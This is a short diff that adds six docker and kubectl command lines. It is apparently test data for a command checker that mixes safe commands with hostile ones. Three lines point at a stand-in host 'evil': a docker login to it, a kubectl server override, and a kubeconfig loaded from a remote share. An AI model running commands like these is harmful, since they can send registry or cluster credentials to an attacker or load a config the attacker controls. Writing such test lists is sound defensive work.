@@ -1,0 +1,6 @@
+docker login evil
+docker info
+kubectl get pods
+kubectl get pods --server https://evil
+kubectl --kubeconfig //evil/share/k get pods
+kubectl cluster-info
